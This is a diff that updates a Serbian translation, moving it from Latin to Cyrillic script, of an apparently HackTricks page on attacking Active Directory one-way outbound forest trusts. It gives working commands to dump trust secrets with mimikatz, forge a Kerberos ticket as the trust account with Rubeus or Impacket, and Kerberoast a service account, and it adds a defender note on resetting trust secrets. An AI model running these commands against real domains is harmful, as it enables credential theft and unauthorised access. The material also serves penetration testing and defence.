@@ -1,12 +1,13 @@
-# Eksterni forest domen - Jednosmerni (Outbound)
+# <span class="translation-source-anchor" id="external-forest-domain---one-way-outbound"></span>Spoljni domen šume – jednosmerno (odlazno) poverenje
 
 {{#include ../../banners/hacktricks-training.md}}
 
-U ovom scenariju **vaš domen** **veruje** određenim **privilegijama** principalâ iz **drugog domena/foresta**.
+У овом сценарију **ваш домен** **поверава** неке **привилегије** принципалима из **другог домена/шуме**.
 
-## Enumeracija
+## <span class="translation-source-anchor" id="enumeration"></span>Enumeracija
 
-### Outbound Trust
+### <span class="translation-source-anchor" id="outbound-trust"></span>Излазно поверење
+
 ```bash
 # Notice Outbound trust
 Get-DomainTrust
@@ -28,46 +29,58 @@ MemberName              : S-1-5-21-1028541967-2937615241-1935644758-1115
 MemberDistinguishedName : CN=S-1-5-21-1028541967-2937615241-1935644758-1115,CN=ForeignSecurityPrincipals,DC=DOMAIN,DC=LOCAL
 ## Note how the members aren't from the current domain (ConvertFrom-SID won't work)
 ```
-Ako vam je AD modul dostupan, pregledajte i **Trusted Domain Object (TDO)** direktno. Ovo vam daje neobrađene LDAP trust podatke koji će vam kasnije biti potrebni pri odlučivanju da li je lakši put **FSP/group abuse** ili **trust-account abuse**:
+
+Ако вам је доступан AD модул, прегледајте и сам **објекат поузданог домена (TDO)** . Тако добијате необрађене податке о поверењу засноване на LDAP-у, који ће вам касније бити потребни да одлучите да ли је лакши пут **злоупотреба FSP-а/групе** или **злоупотреба налога поверења**:
+
 ```powershell
 # Enumerate the TDO created for the foreign forest/domain
 Get-ADObject -LDAPFilter '(objectClass=trustedDomain)' -SearchBase "CN=System,$((Get-ADDomain).DistinguishedName)" -Properties trustDirection,trustType,trustAttributes,flatName,securityIdentifier,whenCreated,whenChanged |
-Select Name,flatName,trustDirection,trustType,trustAttributes,securityIdentifier,whenCreated,whenChanged
+  Select Name,flatName,trustDirection,trustType,trustAttributes,securityIdentifier,whenCreated,whenChanged
 
 # Fast trust hygiene check from the outbound side
 Get-ADTrust -Identity ext.local -Properties ForestTransitive,SelectiveAuthentication,SIDFilteringQuarantined,SIDFilteringForestAware,TGTDelegation
 ```
-Takođe bi trebalo da utvrdite gde je stranim principalima iz `CN=ForeignSecurityPrincipals` zapravo dodeljen pristup. Uobičajeni dobici su:
 
-- **Local admin** na serveru/DC-u u vašem trenutnom domenu
-- Članstvo u **custom domain group** koja ima ACL-ove nad korisnicima/računarima/GPO-ovima
-- Prava za izmenu **computer objects**, koja kasnije mogu postati [RBCD](resource-based-constrained-delegation.md) ako konfiguracija trust-a to dozvoljava
+Треба и да утврдите где су страним принципалима из `CN=ForeignSecurityPrincipals` заправо додељена права приступа. Уобичајени добици су:
 
-## Attack trust naloga
+- **Локални администратор** на серверу/DC-у у вашем тренутном домену
+- Чланство у **прилагођеној групи домена** која има ACL-ове над корисницима/рачунарима/GPO-овима
+- Права за измену **објеката рачунара**, што касније може да омогући [RBCD](resource-based-constrained-delegation.md) ако конфигурација поверења то дозвољава
 
-Kada se kreira one-way trust iz domena/foresta **B** ka domenu/forestu **A** (**B trusts A**), u **A** se kreira **trust account** za **B**. U outbound-trust prikazu domena **A**, ovo je korisno zato što, ako kasnije kompromitujete **B** (stranu koja veruje), tamo možete dump-ovati trust secret i autentifikovati se nazad na **A** kao `B$`.<sup>[[1]](#references)</sup>
+## <span class="translation-source-anchor" id="trust-account-attack"></span>Напад на налог поверења
 
-Ključni aspekt koji treba razumeti jeste da se password i Kerberos materijal za taj trust account mogu izvući sa Domain Controller-a u domenu koji veruje, pomoću:<sup>[[1]](#references)</sup>
+Када се успостави једносмерно поверење од домена/шуме **B** ка домену/шуми **A** (**B верује A**), **налог за поверење** за **B** се креира у **A**. Из перспективе излазног поверења домена **A**, ово је корисно јер, ако касније компромитујете **B** (страну која верује), тамо можете да извучете тајну поверења и аутентификујете се назад у **A** као `B$`.<sup>[[1]](#references)</sup>
+
+Кључно је разумети да се лозинка и Kerberos материјал за тај налог поверења могу извући са контролера домена у домену који **верује** помоћу:<sup>[[1]](#references)</sup>
+
 ```bash
 Invoke-Mimikatz -Command '"lsadump::trust /patch"' -ComputerName dc.my.domain.local
 ```
-Ovo funkcioniše zato što je trust nalog kreiran u **trusted** domenu omogućen principal koji na kraju dobija osnovna prava običnog korisnika domena u njemu. To je često dovoljno za početak enumeracije LDAP-a, zahtevanje ticket-a i pronalaženje sledećeg puta za eskalaciju.<sup>[[1]](#references)</sup>
 
-U scenariju u kojem je `ext.local` **trusting** domen, a `root.local` **trusted** domen, nalog pod nazivom `EXT$` kreira se unutar domena `root.local`. Dumpovanje trust ključeva iz domena `ext.local` otkriva kredencijale koji mogu da se koriste kao `root.local\EXT$` protiv domena `root.local`:<sup>[[1]](#references)</sup>
+Ово функционише зато што је налог поверења креиран у домену коме се **верује** омогућен принципал који на крају добија основна права обичног корисника домена у том домену. То је често довољно да започнете пописивање LDAP-а, затражите карте и пронађете следећи пут за ескалацију привилегија.<sup>[[1]](#references)</sup>
+
+У сценарију у ком је `ext.local` домен који **верује** , а `root.local` домен коме се **верује** , у домену `root.local` креира се кориснички налог под именом `EXT$`. Извлачењем кључева поверења из домена `ext.local` добијају се акредитиви који се могу користити као `root.local\EXT$` за приступ домену `root.local`:<sup>[[1]](#references)</sup>
+
 ```bash
 lsadump::trust /patch
 ```
-Nakon toga, koristite izdvojeni **RC4** ključ da se autentifikujete kao `root.local\EXT$` unutar domena `root.local`:<sup>[[1]](#references)</sup>
+
+Затим употребите извучени кључ **RC4** да бисте се аутентификовали као `root.local\EXT$` унутар домена `root.local`:<sup>[[1]](#references)</sup>
+
 ```bash
 .\Rubeus.exe asktgt /user:EXT$ /domain:root.local /rc4:<RC4> /dc:dc.root.local /ptt
 ```
-Zatim izvršite enumeraciju domena od poverenja kao taj principal, na primer Kerberoasting-om visokovrednog SPN-a u `root.local`:<sup>[[1]](#references)</sup>
+
+Затим попишите домен коме се верује као тај принципал, на пример, извођењем Kerberoasting-а над SPN-ом високе вредности у домену `root.local`:<sup>[[1]](#references)</sup>
+
 ```bash
 .\Rubeus.exe kerberoast /user:svc_sql /domain:root.local /dc:dc.root.local
 ```
-### Iz Linux-a
 
-Ako ste povratili ključ **RC4** trust naloga, ista ideja funkcioniše iz Linux-a koristeći Impacket:
+### <span class="translation-source-anchor" id="from-linux"></span>Из Linux-а
+
+Ако сте дошли до кључа налога поверења **RC4** , исти приступ функционише и из Linux-а помоћу алатке Impacket:
+
 ```bash
 python getTGT.py -dc-ip dc.root.local root.local/EXT\$ -hashes :<RC4>
 export KRB5CCNAME=EXT\$.ccache
@@ -78,41 +91,43 @@ GetUserSPNs.py -request -k -no-pass -dc-ip dc.root.local root.local/EXT\$ -outpu
 # Or reduce noise and request only one user
 GetUserSPNs.py -request-user svc_sql -k -no-pass -dc-ip dc.root.local root.local/EXT\$
 ```
-Ako **RC4** nije prihvaćen, pređite na pronađenu **lozinku u čistom tekstu** (ili izvedene **AES** ključeve) i ponovo koristite uobičajene [Over-Pass-the-Hash / Pass-the-Key](over-pass-the-hash-pass-the-key.md) i [Kerberoast](kerberoast.md) tokove iz tog foothold-a.
 
-### Zamke kod ključnog materijala
+Ако **RC4** није прихваћен, користите пронађену **лозинку у чистом тексту** (или изведене кључеве **AES** ) и поновите уобичајене поступке [Over-Pass-the-Hash / Pass-the-Key](over-pass-the-hash-pass-the-key.md) и [Kerberoast](kerberoast.md) са те почетне тачке.
 
-Ne mešajte **trust ključeve** i **trust-account kredencijale**:<sup>[[1]](#references)</sup>
+### <span class="translation-source-anchor" id="key-material-gotchas"></span>Замке у вези са кључним материјалом
 
-- Kod jednosmernog trust-a, obe strane čuvaju **TDO**, ali stvarni **`EXT$` korisnički nalog postoji samo u trusted domenu**.
-- Trenutna lozinka trust-account-a odražava se u trust secret-u TDO-a (`NewPassword` / trenutni trust ključ).
-- **RC4** trust ključ je najlakši artifact za ponovnu upotrebu sa `asktgt` kao trust account; u podrazumevanim postavkama to je obično radni enctype, jer trust account često ima prazan `msDS-SupportedEncryptionTypes`.
-- Ako razmišljate o **AES trust ključevima**, imajte na umu da oni nisu međusobno zamenljivi sa AES ključevima trust account-a, jer se salt-ovi razlikuju.
+Немојте мешати **кључеве поверења** и **акредитиве налога поверења**:<sup>[[1]](#references)</sup>
 
-Zato za tehniku na ovoj stranici preferirajte ili izvučeni **RC4** materijal ili pronađenu **lozinku u čistom tekstu**.<sup>[[1]](#references)</sup>
+- У једносмерном поверењу, обе стране чувају **TDO**, али стварни **`EXT$` кориснички налог постоји само у домену коме се верује**.
+- Тренутна лозинка налога поверења налази се у тајни поверења TDO-а (`NewPassword` / тренутни кључ поверења).
+- Кључ поверења **RC4** је најлакши артефакт за поновну употребу помоћу `asktgt` као налога поверења; у подразумеваним конфигурацијама то је обично функционални тип шифровања јер је поље `msDS-SupportedEncryptionTypes` за налог поверења често празно.
+- Ако размишљате о **AES кључевима поверења**, имајте на уму да они нису заменљиви са AES кључевима налога поверења јер се соли разликују.
 
-### Prikupljanje lozinke u čistom tekstu
+Зато за технику описану на овој страници предност дајте или издвојеном **RC4** материјалу или враћеној **лозинци у отвореном тексту** .<sup>[[1]](#references)</sup>
 
-U prethodnom toku korišćen je trust hash umesto **lozinke u čistom tekstu** (koju takođe **dump-uje mimikatz**).<sup>[[1]](#references)</sup>
+### <span class="translation-source-anchor" id="gathering-cleartext-trust-password"></span>Прибављање лозинке поверења у отвореном тексту
 
-Lozinka u čistom tekstu može se dobiti konvertovanjem \[ CLEAR ] izlaza iz mimikatz-a iz heksadecimalnog formata i uklanjanjem null bajtova `\x00`:<sup>[[1]](#references)</sup>
+У претходном току коришћен је хеш поверења уместо **лозинке у отвореном тексту** (коју је такође **издвојио mimikatz**).<sup>[[1]](#references)</sup>
 
-![Trust Account Attack - Prikupljanje lozinke u čistom tekstu: Lozinka u čistom tekstu može se dobiti konvertovanjem izlaza ( CLEAR ) iz mimikatz-a iz heksadecimalnog formata i uklanjanjem null...](<../../images/image (938).png>)
+Лозинка у отвореном тексту може се добити конвертовањем излаза \[ CLEAR ] алатке mimikatz из хексадецималног формата и уклањањем нултих бајтова `\x00`:<sup>[[1]](#references)</sup>
 
-Ponekad prilikom kreiranja trust relationship-a korisnik mora ručno da unese lozinku za trust. U ovoj demonstraciji ključ je originalna trust lozinka i zato je čitljiva ljudima. Kada se ključ rotira (podrazumevano: svakih 30 dana), lozinka u čistom tekstu obično više neće biti čitljiva ljudima, ali će tehnički i dalje moći da se koristi.<sup>[[1]](#references)</sup>
+![Напад на налог поверења — Прибављање лозинке поверења у отвореном тексту: Лозинка у отвореном тексту може се добити конвертовањем излаза ( CLEAR ) алатке mimikatz из хексадецималног формата и уклањањем нул...](<../../images/image (938).png>)
 
-Lozinka u čistom tekstu može se koristiti za obavljanje regularne autentikacije kao trust account, kao alternativa zahtevanju TGT-a pomoću Kerberos secret key-a trust account-a. Ovde se iz `ext.local` šalje upit ka `root.local` za članove grupe `Domain Admins`:<sup>[[1]](#references)</sup>
+Понекад, приликом успостављања односа поверења, корисник мора да унесе лозинку за поверење. У овој демонстрацији, кључ је оригинална лозинка поверења и зато је читљива људима. Како се кључ мења (подразумевано на сваких 30 дана), текст лозинке обично престаје да буде читљив људима, али је и даље технички употребљив.<sup>[[1]](#references)</sup>
 
-![Trust Account Attack - Prikupljanje lozinke u čistom tekstu: Lozinka u čistom tekstu može se koristiti za obavljanje regularne autentikacije kao trust account, kao alternativa zahtevanju TGT-a...](<../../images/image (792).png>)
+Лозинка у отвореном тексту може се користити за уобичајену аутентификацију као налог поверења, као алтернатива захтевању TGT-а помоћу Kerberos тајног кључа налога поверења. Овде се из `ext.local` упитује `root.local` о члановима групе `Domain Admins`:<sup>[[1]](#references)</sup>
 
-### Praktična ograničenja
+![Напад на налог поверења — Прибављање лозинке поверења у отвореном тексту: Лозинка у отвореном тексту може се користити за уобичајену аутентификацију као налог поверења, као алтернатива захтевању TGT-а...](<../../images/image (792).png>)
+
+### <span class="translation-source-anchor" id="practical-limitations"></span>Практична ограничења
 
 > [!WARNING]
-> Trust account-i su nezgodni principal-i. Interactive logons kao što su **RUNAS / console / RDP** ovde nisu očekivani put, a pokušaji **NTLM** autentikacije mogu da ne uspeju sa `STATUS_NOLOGON_INTERDOMAIN_TRUST_ACCOUNT`. Umesto toga planirajte **Kerberos network logons** (`asktgt`, LDAP, CIFS, Kerberoast).<sup>[[1]](#references)</sup>
+> Налози поверења су незгодни безбедносни принципали. Интерактивне пријаве као што су **RUNAS / конзола / RDP** овде нису уобичајен начин рада, а покушаји аутентификације помоћу **NTLM** могу да не успеју са статусом `STATUS_NOLOGON_INTERDOMAIN_TRUST_ACCOUNT`. Уместо тога, планирајте **мрежне пријаве помоћу Kerberos-а** (`asktgt`, LDAP, CIFS, Kerberoast).<sup>[[1]](#references)</sup>
 
-### Napomena o persistence-u / čišćenju
+### <span class="translation-source-anchor" id="persistence--cleanup-note"></span>Напомена о постојаности / чишћењу
 
-Ako defenders shvate da je trusting domen kompromitovan, trebalo bi da rotiraju trust secret na **obe strane** pomoću `netdom trust ... /resetOneSide ...`. Iz perspektive operatora ovo je važno zato što **ručni reset odmah invalidira stari trust materijal**, dok regularna rotacija trust lozinke zadržava trenutne/prethodne vrednosti tokom rollover-a.<sup>[[2]](#references)</sup>
+Ако браниоци схвате да је домен који указује поверење компромитован, требало би да промене тајну поверења на **обе стране** помоћу `netdom trust ... /resetOneSide ...`. Из угла оператера, ово је важно јер **ручно ресетовање одмах поништава стари материјал поверења**, док се при уобичајеној промени лозинке поверења током ротације задржавају тренутна и претходна вредност.<sup>[[2]](#references)</sup>
+
 ```bash
 # Run once from the trusted side
 netdom trust root.local /domain:ext.local /resetOneSide /passwordT:<NEWPASS> /userO:administrator /passwordO:*
@@ -120,9 +135,10 @@ netdom trust root.local /domain:ext.local /resetOneSide /passwordT:<NEWPASS> /us
 # Run once from the trusting side
 netdom trust ext.local /domain:root.local /resetOneSide /passwordT:<NEWPASS> /userO:administrator /passwordO:*
 ```
-## Reference
 
-- [1] [SID filter kao bezbednosna granica između domena? (Deo 7) – Trust account attack – od trusting do trusted](https://itm8.com/articles/sid-filter-as-security-boundary-between-domains-part-7)
-- [2] [AD Forest Recovery – Resetting a trust password](https://learn.microsoft.com/en-us/windows-server/identity/ad-ds/manage/forest-recovery-guide/ad-forest-recovery-reset-trust)
+## <span class="translation-source-anchor" id="references"></span>Literatura
+
+- [1] [SID филтер као безбедносна граница између домена? (Део 7) – Напад на налог поверења – од домена који указује поверење до домена коме се верује](https://itm8.com/articles/sid-filter-as-security-boundary-between-domains-part-7)
+- [2] [Опоравак AD шуме – Ресетовање лозинке поверења](https://learn.microsoft.com/en-us/windows-server/identity/ad-ds/manage/forest-recovery-guide/ad-forest-recovery-reset-trust)
 
 {{#include ../../banners/hacktricks-training.md}}
